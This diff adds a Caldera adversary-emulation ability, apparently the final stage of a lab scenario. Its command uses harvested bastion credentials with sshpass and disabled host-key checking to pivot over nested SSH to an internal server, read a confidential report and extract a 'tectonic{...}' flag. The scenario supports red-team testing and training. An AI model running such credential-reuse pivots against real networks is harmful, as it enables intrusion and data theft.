@@ -1,0 +1,39 @@
+- requirements:
+  - module: plugins.stockpile.app.requirements.paw_provenance
+    relationship_match:
+    - source: bastion.user
+      edge: ''
+      target: ''
+  - module: plugins.stockpile.app.requirements.paw_provenance
+    relationship_match:
+    - source: bastion.password
+      edge: ''
+      target: ''
+  name: "BYOD Pivot - Read objective file on internal-server"
+  description: >-
+    Final stage: through the nested SSH pivot, read the confidential
+    quarterly report on internal-server and extract the instance's flag -
+    the scenario's objective, only reachable by chaining the BYOD
+    compromise all the way to corp_net.
+  tactic: collection
+  technique_id: T1005
+  technique_name: Data from Local System
+  executors:
+  - cleanup: []
+    timeout: 60
+    platform: linux
+    name: sh
+    payloads: []
+    parsers:
+    - module: plugins.stockpile.app.parsers.basic
+      parserconfigs:
+      - source: corp.flag
+        edge: ''
+        target: ''
+    command: >-
+      sshpass -p #{bastion.password} ssh -o StrictHostKeyChecking=no -o
+      UserKnownHostsFile=/dev/null #{bastion.user}@bastion "sshpass -p
+      #{bastion.password} ssh -o StrictHostKeyChecking=no -o
+      UserKnownHostsFile=/dev/null #{bastion.user}@internal-server cat
+      /srv/internal/quarterly_report.txt" | grep -oE "tectonic\{[^}]*\}"
+  id: d90b0e98-2597-4c33-bac9-27b4dd3efbe8
